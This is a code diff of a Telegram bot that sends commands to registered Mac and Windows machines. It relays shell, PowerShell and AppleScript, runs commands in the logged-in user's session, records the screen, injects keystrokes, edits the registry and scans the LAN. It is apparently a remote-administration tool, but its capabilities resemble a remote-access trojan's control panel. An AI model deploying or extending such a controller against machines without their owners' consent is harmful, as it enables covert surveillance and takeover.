-  const chatId = ctx.chat.id;
-
-  if (target) {
-    const device = await resolveDevice(target);
-    if (!device) return reply(chatId, `Device \`${target}\` not found. See /devices.`);
-    enqueue(chatId, device.deviceId, device.hostname, cmd);
-  } else {
-    await broadcast(chatId, cmd, cmd);
-  }
+  await dispatchTarget(ctx.chat.id, target, cmd, cmd);
 });
 
-// ── Parameterized mackit commands ─────────────────────────────────────────────
+// /cmd [@target] <cmd.exe command> (Windows cmd.exe)
+bot.hears(/^\/cmd(?: @([\w.-]+))? ([\s\S]+)$/, async (ctx) => {
+  if (!isAuthorized(ctx)) return;
+  const target = ctx.match[1];
+  const cmd    = ctx.match[2].trim();
+  await dispatchTarget(ctx.chat.id, target, { windows: `__winkit__:cmd ${cmd}`, darwin: cmd }, `/cmd ${cmd}`);
+});
 
-// /screenshotwindow [@host] <name>  – screenshot a named window
+// /asuser [@target] <powershell command> (runs in active desktop user session)
+bot.hears(/^\/asuser(?: @([\w.-]+))? ([\s\S]+)$/, async (ctx) => {
+  if (!isAuthorized(ctx)) return;
+  const target = ctx.match[1];
+  const cmd    = ctx.match[2].trim();
+  await dispatchTarget(ctx.chat.id, target, { windows: `__winkit__:asuser ${cmd}`, darwin: cmd }, `/asuser ${cmd}`);
+});
+
+// ── Parameterized native commands (mackit + winkit) ───────────────────────────
+
+// /screenshotwindow [@host] <name>
 bot.hears(/^\/screenshotwindow(?: @?([\w.-]+))? (.+)$/, async (ctx) => {
   if (!isAuthorized(ctx)) return;
   const target = ctx.match[1];
   const name   = ctx.match[2].trim();
-  const cmd    = `__mackit__:screenshot-window ${name}`;
-  const chatId = ctx.chat.id;
-  if (target) {
-    const device = await resolveDevice(target);
-    if (!device) return reply(chatId, `Device \`${target}\` not found. See /devices.`);
-    enqueue(chatId, device.deviceId, device.hostname, cmd, 'screenshot');
-  } else {
-    await broadcast(chatId, cmd, `/screenshotwindow ${name}`, 'screenshot');
-  }
+  await dispatchTarget(
+    ctx.chat.id,
+    target,
+    { darwin: `__mackit__:screenshot-window ${name}`, windows: `__winkit__:screenshot-window ${name}` },
+    `/screenshotwindow ${name}`,
+    'screenshot'
+  );
 });
 
-// /record [@host] [seconds]  – screen record
+// /record [@host] [seconds]
 bot.hears(/^\/record(?: @?([\w.-]+))?(?: (\d+))?$/, async (ctx) => {
   if (!isAuthorized(ctx)) return;
   const target = ctx.match[1];
   const secs   = ctx.match[2] ?? '10';
-  const cmd    = `__mackit__:record ${secs}`;
-  const chatId = ctx.chat.id;
-  if (target) {
-    const device = await resolveDevice(target);
-    if (!device) return reply(chatId, `Device \`${target}\` not found. See /devices.`);
-    enqueue(chatId, device.deviceId, device.hostname, cmd);
-  } else {
-    await broadcast(chatId, cmd, `/record ${secs}s`);
-  }
+  await dispatchTarget(
+    ctx.chat.id,
+    target,
+    { darwin: `__mackit__:record ${secs}`, windows: `__winkit__:record ${secs}` },
+    `/record ${secs}s`
+  );
 });
 
-// /pid [@host] <name>  – get PID for process name
+// /pid [@host] <name>
 bot.hears(/^\/pid(?: @?([\w.-]+))? (.+)$/, async (ctx) => {
   if (!isAuthorized(ctx)) return;
   const target = ctx.match[1];
   const name   = ctx.match[2].trim();
-  const cmd    = `__mackit__:pid ${name}`;
-  const chatId = ctx.chat.id;
-  if (target) {
-    const device = await resolveDevice(target);
-    if (!device) return reply(chatId, `Device \`${target}\` not found. See /devices.`);
-    enqueue(chatId, device.deviceId, device.hostname, cmd);
-  } else {
-    await broadcast(chatId, cmd, `/pid ${name}`);
-  }
+  await dispatchTarget(
+    ctx.chat.id,
+    target,
+    { darwin: `__mackit__:pid ${name}`, windows: `__winkit__:pid ${name}` },
+    `/pid ${name}`
+  );
 });
 
-// /entitlements [@host] <pid|path>  – dump entitlements
+// /entitlements [@host] <pid|path>
 bot.hears(/^\/entitlements(?: @?([\w.-]+))? (.+)$/, async (ctx) => {
   if (!isAuthorized(ctx)) return;
   const target = ctx.match[1];
   const arg    = ctx.match[2].trim();
-  const cmd    = `__mackit__:entitlements ${arg}`;
-  const chatId = ctx.chat.id;
-  if (target) {
-    const device = await resolveDevice(target);
-    if (!device) return reply(chatId, `Device \`${target}\` not found. See /devices.`);
-    enqueue(chatId, device.deviceId, device.hostname, cmd);
-  } else {
-    await broadcast(chatId, cmd, `/entitlements ${arg}`);
-  }
+  await dispatchTarget(ctx.chat.id, target, `__mackit__:entitlements ${arg}`, `/entitlements ${arg}`);
 });
 
-// /kill [@host] <pid>  – kill process by PID
-bot.hears(/^\/kill(?: @?([\w.-]+))? (\d+)$/, async (ctx) => {
+// /kill [@host] <pid|name>
+bot.hears(/^\/kill(?: @?([\w.-]+))? (\S+)$/, async (ctx) => {
   if (!isAuthorized(ctx)) return;
   const target = ctx.match[1];
-  const pid    = ctx.match[2];
-  const cmd    = `__mackit__:kill ${pid}`;
-  const chatId = ctx.chat.id;
-  if (target) {
-    const device = await resolveDevice(target);
-    if (!device) return reply(chatId, `Device \`${target}\` not found. See /devices.`);
-    enqueue(chatId, device.deviceId, device.hostname, cmd);
-  } else {
-    await broadcast(chatId, cmd, `/kill ${pid}`);
-  }
+  const victim = ctx.match[2].trim();
+  await dispatchTarget(
+    ctx.chat.id,
+    target,
+    { darwin: `__mackit__:kill ${victim}`, windows: `__winkit__:kill ${victim}` },
+    `/kill ${victim}`
+  );
 });
 
-// /isrunning [@host] <name>  – check if process is running
+// /isrunning [@host] <name>
 bot.hears(/^\/isrunning(?: @?([\w.-]+))? (.+)$/, async (ctx) => {
   if (!isAuthorized(ctx)) return;
   const target = ctx.match[1];
   const name   = ctx.match[2].trim();
-  const cmd    = `__mackit__:isrunning ${name}`;
-  const chatId = ctx.chat.id;
-  if (target) {
-    const device = await resolveDevice(target);
-    if (!device) return reply(chatId, `Device \`${target}\` not found. See /devices.`);
-    enqueue(chatId, device.deviceId, device.hostname, cmd);
-  } else {
-    await broadcast(chatId, cmd, `/isrunning ${name}`);
-  }
+  await dispatchTarget(
+    ctx.chat.id,
+    target,
+    { darwin: `__mackit__:isrunning ${name}`, windows: `__winkit__:isrunning ${name}` },
+    `/isrunning ${name}`
+  );
 });
 
-// /tcccheck [@host] <service>  – check one TCC service
+// /tcccheck [@host] <service>
 bot.hears(/^\/tcccheck(?: @?([\w.-]+))? (\S+)$/, async (ctx) => {
   if (!isAuthorized(ctx)) return;
-  const target  = ctx.match[1];
-  const service = ctx.match[2].trim();
-  const cmd     = `__mackit__:tcc-check ${service}`;
-  const chatId  = ctx.chat.id;
-  if (target) {
-    const device = await resolveDevice(target);
-    if (!device) return reply(chatId, `Device \`${target}\` not found. See /devices.`);
-    enqueue(chatId, device.deviceId, device.hostname, cmd);
-  } else {
-    await broadcast(chatId, cmd, `/tcccheck ${service}`);
-  }
+  await dispatchTarget(ctx.chat.id, ctx.match[1], `__mackit__:tcc-check ${ctx.match[2].trim()}`, `/tcccheck`);
 });
 
-// /axattr [@host] <app> <attr>  – get AX attribute
+// /axattr [@host] <app> <attr>
 bot.hears(/^\/axattr(?: @?([\w.-]+))? (\S+) (\S+)$/, async (ctx) => {
   if (!isAuthorized(ctx)) return;
-  const target = ctx.match[1];
-  const app    = ctx.match[2].trim();
-  const attr   = ctx.match[3].trim();
-  const cmd    = `__mackit__:ax-attr ${app} ${attr}`;
-  const chatId = ctx.chat.id;
-  if (target) {
-    const device = await resolveDevice(target);
-    if (!device) return reply(chatId, `Device \`${target}\` not found. See /devices.`);
-    enqueue(chatId, device.deviceId, device.hostname, cmd);
-  } else {
-    await broadcast(chatId, cmd, `/axattr ${app} ${attr}`);
-  }
+  await dispatchTarget(ctx.chat.id, ctx.match[1], `__mackit__:ax-attr ${ctx.match[2].trim()} ${ctx.match[3].trim()}`, `/axattr`);
 });
 
-// /axchildren [@host] <app>  – list AX children
+// /axchildren [@host] <app>
 bot.hears(/^\/axchildren(?: @?([\w.-]+))? (.+)$/, async (ctx) => {
   if (!isAuthorized(ctx)) return;
-  const target = ctx.match[1];
-  const app    = ctx.match[2].trim();
-  const cmd    = `__mackit__:ax-children ${app}`;
-  const chatId = ctx.chat.id;
-  if (target) {
-    const device = await resolveDevice(target);
-    if (!device) return reply(chatId, `Device \`${target}\` not found. See /devices.`);
-    enqueue(chatId, device.deviceId, device.hostname, cmd);
-  } else {
-    await broadcast(chatId, cmd, `/axchildren ${app}`);
-  }
+  await dispatchTarget(ctx.chat.id, ctx.match[1], `__mackit__:ax-children ${ctx.match[2].trim()}`, `/axchildren`);
 });
 
-// /axdescribe [@host] <path>  – describe AX element at path
+// /axdescribe [@host] <path>
 bot.hears(/^\/axdescribe(?: @?([\w.-]+))? (.+)$/, async (ctx) => {
   if (!isAuthorized(ctx)) return;
-  const target = ctx.match[1];
-  const path   = ctx.match[2].trim();
-  const cmd    = `__mackit__:ax-describe ${path}`;
-  const chatId = ctx.chat.id;
-  if (target) {
-    const device = await resolveDevice(target);
-    if (!device) return reply(chatId, `Device \`${target}\` not found. See /devices.`);
-    enqueue(chatId, device.deviceId, device.hostname, cmd);
-  } else {
-    await broadcast(chatId, cmd, `/axdescribe ${path}`);
-  }
+  await dispatchTarget(ctx.chat.id, ctx.match[1], `__mackit__:ax-describe ${ctx.match[2].trim()}`, `/axdescribe`);
 });
 
-// /axfocus [@host] <app> <path>  – focus AX element
+// /axfocus [@host] <app> <path>
 bot.hears(/^\/axfocus(?: @?([\w.-]+))? (\S+) (.+)$/, async (ctx) => {
   if (!isAuthorized(ctx)) return;
-  const target = ctx.match[1];
-  const app    = ctx.match[2].trim();
-  const path   = ctx.match[3].trim();
-  const cmd    = `__mackit__:ax-focus ${app} ${path}`;
-  const chatId = ctx.chat.id;
-  if (target) {
-    const device = await resolveDevice(target);
-    if (!device) return reply(chatId, `Device \`${target}\` not found. See /devices.`);
-    enqueue(chatId, device.deviceId, device.hostname, cmd);
-  } else {
-    await broadcast(chatId, cmd, `/axfocus ${app} ${path}`);
-  }
+  await dispatchTarget(ctx.chat.id, ctx.match[1], `__mackit__:ax-focus ${ctx.match[2].trim()} ${ctx.match[3].trim()}`, `/axfocus`);
 });
 
-// /notify [@host] <title> | <msg>  – send macOS notification
+// /notify [@host] <title> | <msg>
 bot.hears(/^\/notify(?: @?([\w.-]+))? (.+)$/, async (ctx) => {
   if (!isAuthorized(ctx)) return;
-  const target = ctx.match[1];
-  const args   = ctx.match[2].trim();
-  const cmd    = `__mackit__:notify ${args}`;
-  const chatId = ctx.chat.id;
-  if (target) {
-    const device = await resolveDevice(target);
-    if (!device) return reply(chatId, `Device \`${target}\` not found. See /devices.`);
-    enqueue(chatId, device.deviceId, device.hostname, cmd);
-  } else {
-    await broadcast(chatId, cmd, `/notify ${args}`);
-  }
+  const args = ctx.match[2].trim();
+  await dispatchTarget(
+    ctx.chat.id,
+    ctx.match[1],
+    { darwin: `__mackit__:notify ${args}`, windows: `__winkit__:notify ${args}` },
+    `/notify ${args}`
+  );
 });
 
-// /dialog [@host] <message>  – show dialog on Mac
+// /dialog [@host] <message>
 bot.hears(/^\/dialog(?: @?([\w.-]+))? (.+)$/, async (ctx) => {
   if (!isAuthorized(ctx)) return;
-  const target = ctx.match[1];
-  const msg    = ctx.match[2].trim();
-  const cmd    = `__mackit__:dialog ${msg}`;
-  const chatId = ctx.chat.id;
-  if (target) {
-    const device = await resolveDevice(target);
-    if (!device) return reply(chatId, `Device \`${target}\` not found. See /devices.`);
-    enqueue(chatId, device.deviceId, device.hostname, cmd);
-  } else {
-    await broadcast(chatId, cmd, `/dialog ${msg}`);
-  }
+  const msg = ctx.match[2].trim();
+  await dispatchTarget(
+    ctx.chat.id,
+    ctx.match[1],
+    { darwin: `__mackit__:dialog ${msg}`, windows: `__winkit__:dialog ${msg}` },
+    `/dialog ${msg}`
+  );
 });
 
-// /keystroke [@host] <key> [mods]  – send keystroke
+// /keystroke [@host] <key> [mods]
 bot.hears(/^\/keystroke(?: @?([\w.-]+))? (.+)$/, async (ctx) => {
   if (!isAuthorized(ctx)) return;
-  const target = ctx.match[1];
-  const args   = ctx.match[2].trim();
-  const cmd    = `__mackit__:keystroke ${args}`;
-  const chatId = ctx.chat.id;
-  if (target) {
-    const device = await resolveDevice(target);
-    if (!device) return reply(chatId, `Device \`${target}\` not found. See /devices.`);
-    enqueue(chatId, device.deviceId, device.hostname, cmd);
-  } else {
-    await broadcast(chatId, cmd, `/keystroke ${args}`);
-  }
+  const args = ctx.match[2].trim();
+  await dispatchTarget(
+    ctx.chat.id,
+    ctx.match[1],
+    { darwin: `__mackit__:keystroke ${args}`, windows: `__winkit__:keystroke ${args}` },
+    `/keystroke ${args}`
+  );
 });
 
-// /keycode [@host] <code> [mods]  – send key code
+// /keycode [@host] <code> [mods]
 bot.hears(/^\/keycode(?: @?([\w.-]+))? (.+)$/, async (ctx) => {
   if (!isAuthorized(ctx)) return;
-  const target = ctx.match[1];
-  const args   = ctx.match[2].trim();
-  const cmd    = `__mackit__:keycode ${args}`;
-  const chatId = ctx.chat.id;
-  if (target) {
-    const device = await resolveDevice(target);
-    if (!device) return reply(chatId, `Device \`${target}\` not found. See /devices.`);
-    enqueue(chatId, device.deviceId, device.hostname, cmd);
-  } else {
-    await broadcast(chatId, cmd, `/keycode ${args}`);
-  }
+  await dispatchTarget(ctx.chat.id, ctx.match[1], `__mackit__:keycode ${ctx.match[2].trim()}`, `/keycode`);
 });
 
-// /logwatch [@host] <process> <seconds>  – watch process logs
+// /logwatch [@host] <process> <seconds>
 bot.hears(/^\/logwatch(?: @?([\w.-]+))? (\S+) (\d+)$/, async (ctx) => {
   if (!isAuthorized(ctx)) return;
-  const target = ctx.match[1];
-  const proc   = ctx.match[2].trim();
-  const secs   = ctx.match[3];
-  const cmd    = `__mackit__:logwatch ${proc} ${secs}`;
-  const chatId = ctx.chat.id;
-  if (target) {
-    const device = await resolveDevice(target);
-    if (!device) return reply(chatId, `Device \`${target}\` not found. See /devices.`);
-    enqueue(chatId, device.deviceId, device.hostname, cmd);
-  } else {
-    await broadcast(chatId, cmd, `/logwatch ${proc} ${secs}s`);
-  }
+  await dispatchTarget(ctx.chat.id, ctx.match[1], `__mackit__:logwatch ${ctx.match[2].trim()} ${ctx.match[3]}`, `/logwatch`);
 });
 
-// /script [@host] <applescript>  – run AppleScript inline
+// /script [@host] <applescript or powershell>
 bot.hears(/^\/script(?: @?([\w.-]+))? ([\s\S]+)$/, async (ctx) => {
   if (!isAuthorized(ctx)) return;
-  const target = ctx.match[1];
-  const code   = ctx.match[2].trim();
-  const cmd    = `__mackit__:script ${code}`;
-  const chatId = ctx.chat.id;
-  if (target) {
-    const device = await resolveDevice(target);
-    if (!device) return reply(chatId, `Device \`${target}\` not found. See /devices.`);
-    enqueue(chatId, device.deviceId, device.hostname, cmd);
-  } else {
-    await broadcast(chatId, cmd, `/script ...`);
-  }
+  const code = ctx.match[2].trim();
+  await dispatchTarget(
+    ctx.chat.id,
+    ctx.match[1],
+    { darwin: `__mackit__:script ${code}`, windows: `__winkit__:ps ${code}` },
+    `/script ...`
+  );
 });
 
-// ─── Core: enqueue + broadcast ────────────────────────────────────────────────
-async function broadcast(chatId, cmd, label, type) {
+// ── Overpowered Windows / Cross-platform commands ─────────────────────────────
+
+bot.hears(/^\/focuswin(?: @?([\w.-]+))? (.+)$/, async (ctx) => {
+  if (!isAuthorized(ctx)) return;
+  await dispatchTarget(ctx.chat.id, ctx.match[1], { windows: `__winkit__:focus-window ${ctx.match[2].trim()}` }, `/focuswin`);
+});
+
+bot.hears(/^\/minwin(?: @?([\w.-]+))? (.+)$/, async (ctx) => {
+  if (!isAuthorized(ctx)) return;
+  await dispatchTarget(ctx.chat.id, ctx.match[1], { windows: `__winkit__:minimize-window ${ctx.match[2].trim()}` }, `/minwin`);
+});
+
+bot.hears(/^\/maxwin(?: @?([\w.-]+))? (.+)$/, async (ctx) => {
+  if (!isAuthorized(ctx)) return;
+  await dispatchTarget(ctx.chat.id, ctx.match[1], { windows: `__winkit__:maximize-window ${ctx.match[2].trim()}` }, `/maxwin`);
+});
+
+bot.hears(/^\/closewin(?: @?([\w.-]+))? (.+)$/, async (ctx) => {
+  if (!isAuthorized(ctx)) return;
+  await dispatchTarget(ctx.chat.id, ctx.match[1], { windows: `__winkit__:close-window ${ctx.match[2].trim()}` }, `/closewin`);
+});
+
+bot.hears(/^\/services(?: @?([\w.-]+))?(?: (.+))?$/, async (ctx) => {
+  if (!isAuthorized(ctx)) return;
+  const filter = (ctx.match[2] ?? '').trim();
+  await dispatchTarget(ctx.chat.id, ctx.match[1], { windows: `__winkit__:services ${filter}`.trim() }, `/services`);
+});
+
+bot.hears(/^\/svcstart(?: @?([\w.-]+))? (.+)$/, async (ctx) => {
+  if (!isAuthorized(ctx)) return;
+  await dispatchTarget(ctx.chat.id, ctx.match[1], { windows: `__winkit__:service-start ${ctx.match[2].trim()}` }, `/svcstart`);
+});
+
+bot.hears(/^\/svcstop(?: @?([\w.-]+))? (.+)$/, async (ctx) => {
+  if (!isAuthorized(ctx)) return;
+  await dispatchTarget(ctx.chat.id, ctx.match[1], { windows: `__winkit__:service-stop ${ctx.match[2].trim()}` }, `/svcstop`);
+});
+
+bot.hears(/^\/svcrestart(?: @?([\w.-]+))? (.+)$/, async (ctx) => {
+  if (!isAuthorized(ctx)) return;
+  await dispatchTarget(ctx.chat.id, ctx.match[1], { windows: `__winkit__:service-restart ${ctx.match[2].trim()}` }, `/svcrestart`);
+});
+
+bot.hears(/^\/events(?: @?([\w.-]+))?(?: (\S+))?(?: (\d+))?$/, async (ctx) => {
+  if (!isAuthorized(ctx)) return;
+  const logName = ctx.match[2] ?? 'System';
+  const count   = ctx.match[3] ?? '20';
+  await dispatchTarget(ctx.chat.id, ctx.match[1], { windows: `__winkit__:events ${logName} ${count}` }, `/events`);
+});
+
+bot.hears(/^\/regget(?: @?([\w.-]+))? (.+)$/, async (ctx) => {
+  if (!isAuthorized(ctx)) return;
+  await dispatchTarget(ctx.chat.id, ctx.match[1], { windows: `__winkit__:reg-get ${ctx.match[2].trim()}` }, `/regget`);
+});
+
+bot.hears(/^\/regset(?: @?([\w.-]+))? (.+)$/, async (ctx) => {
+  if (!isAuthorized(ctx)) return;
+  await dispatchTarget(ctx.chat.id, ctx.match[1], { windows: `__winkit__:reg-set ${ctx.match[2].trim()}` }, `/regset`);
+});
+
+bot.hears(/^\/regdel(?: @?([\w.-]+))? (.+)$/, async (ctx) => {
+  if (!isAuthorized(ctx)) return;
+  await dispatchTarget(ctx.chat.id, ctx.match[1], { windows: `__winkit__:reg-del ${ctx.match[2].trim()}` }, `/regdel`);
+});
+
+bot.hears(/^\/volume(?: @?([\w.-]+))? (\d+)$/, async (ctx) => {
+  if (!isAuthorized(ctx)) return;
+  const lvl = ctx.match[2];
+  await dispatchTarget(
+    ctx.chat.id,
+    ctx.match[1],
+    { darwin: `osascript -e 'set volume output volume ${lvl}'`, windows: `__winkit__:volume ${lvl}` },
+    `/volume ${lvl}`
+  );
+});
+
+bot.hears(/^\/say(?: @?([\w.-]+))? (.+)$/, async (ctx) => {
+  if (!isAuthorized(ctx)) return;
+  const text = ctx.match[2].trim();
+  await dispatchTarget(
+    ctx.chat.id,
+    ctx.match[1],
+    { darwin: `say "${text.replace(/"/g, '\\"')}"`, windows: `__winkit__:say ${text}` },
+    `/say`
+  );
+});
+
+bot.hears(/^\/mouse(?: @?([\w.-]+))? (.+)$/, async (ctx) => {
+  if (!isAuthorized(ctx)) return;
+  await dispatchTarget(ctx.chat.id, ctx.match[1], { windows: `__winkit__:mouse ${ctx.match[2].trim()}` }, `/mouse`);
+});
+
+bot.hears(/^\/wol(?: @?([\w.-]+))? (\S+)$/, async (ctx) => {
+  if (!isAuthorized(ctx)) return;
+  await dispatchTarget(ctx.chat.id, ctx.match[1], { windows: `__winkit__:wol ${ctx.match[2].trim()}` }, `/wol`);
+});
+
+bot.hears(/^\/lanscan(?: @?([\w.-]+))?(?: (\S+))?$/, async (ctx) => {
+  if (!isAuthorized(ctx)) return;
+  const sub = (ctx.match[2] ?? '').trim();
+  await dispatchTarget(ctx.chat.id, ctx.match[1], { windows: `__winkit__:lanscan ${sub}`.trim() }, `/lanscan`);
+});
+
+bot.hears(/^\/portcheck(?: @?([\w.-]+))? (.+)$/, async (ctx) => {
+  if (!isAuthorized(ctx)) return;
+  await dispatchTarget(ctx.chat.id, ctx.match[1], { windows: `__winkit__:portcheck ${ctx.match[2].trim()}` }, `/portcheck`);
+});
+
+bot.hears(/^\/findfile(?: @?([\w.-]+))? (.+)$/, async (ctx) => {
+  if (!isAuthorized(ctx)) return;
+  await dispatchTarget(ctx.chat.id, ctx.match[1], { windows: `__winkit__:findfile ${ctx.match[2].trim()}` }, `/findfile`);
+});
+
+bot.hears(/^\/tail(?: @?([\w.-]+))? (.+)$/, async (ctx) => {
+  if (!isAuthorized(ctx)) return;
+  await dispatchTarget(ctx.chat.id, ctx.match[1], { windows: `__winkit__:tail ${ctx.match[2].trim()}` }, `/tail`);
+});
+
+bot.hears(/^\/zip(?: @?([\w.-]+))? (.+)$/, async (ctx) => {
+  if (!isAuthorized(ctx)) return;
+  await dispatchTarget(ctx.chat.id, ctx.match[1], { windows: `__winkit__:zip ${ctx.match[2].trim()}` }, `/zip`);
+});
+
+bot.hears(/^\/winget(?: @?([\w.-]+))? (.+)$/, async (ctx) => {
+  if (!isAuthorized(ctx)) return;
+  await dispatchTarget(ctx.chat.id, ctx.match[1], { windows: `__winkit__:winget ${ctx.match[2].trim()}` }, `/winget`);
+});
+
+// ─── Core: dispatchTarget + broadcast + enqueue ───────────────────────────────
+async function dispatchTarget(chatId, target, cmdSpec, label, type) {
+  if (target) {
+    const q = target.toLowerCase();
+    if (q === 'windows' || q === 'win' || q === 'mac' || q === 'darwin') {
+      const wantOS = (q === 'windows' || q === 'win') ? 'windows' : 'darwin';
+      const devices = (await getDevices(true)).filter((d) => (d.os || 'darwin') === wantOS);
+      if (!devices.length) return reply(chatId, `No *${wantOS}* devices registered.`);
+      return broadcastToDevices(chatId, devices, cmdSpec, label, type);
+    }
+    const device = await resolveDevice(target);
+    if (!device) return reply(chatId, `Device \`${target}\` not found. See /devices.`);
+    const cmd = resolveCmdForDevice(cmdSpec, device);
+    if (!cmd) return reply(chatId, `Command \`${label}\` is not supported on *${device.hostname}* (${device.os || 'darwin'}).`);
+    enqueue(chatId, device.deviceId, device.hostname, cmd, type);
+    return;
+  }
+  await broadcast(chatId, cmdSpec, label, type);
+}
+
+async function broadcast(chatId, cmdSpec, label, type) {
   const devices = await getDevices();
   if (!devices.length) return reply(chatId, 'No devices registered yet.');
-  reply(chatId, `📡 Broadcasting to *${devices.length}* Mac(s):\n\`\`\`\n${label}\n\`\`\``);
-  for (const d of devices) enqueue(chatId, d.deviceId, d.hostname, cmd, type);
+  await broadcastToDevices(chatId, devices, cmdSpec, label, type);
+}
+
+async function broadcastToDevices(chatId, devices, cmdSpec, label, type) {
+  const targets = devices
+    .map((d) => ({ device: d, cmd: resolveCmdForDevice(cmdSpec, d) }))
+    .filter((x) => Boolean(x.cmd));
+  if (!targets.length) {
+    return reply(chatId, `No connected devices support \`${label}\`.`);
+  }
+  reply(chatId, `📡 Broadcasting to *${targets.length}* device(s):\n\`\`\`\n${label}\n\`\`\``);
+  for (const { device, cmd } of targets) {
+    enqueue(chatId, device.deviceId, device.hostname, cmd, type);
+  }
 }
 
 function enqueue(chatId, deviceId, hostname, cmd, type) {
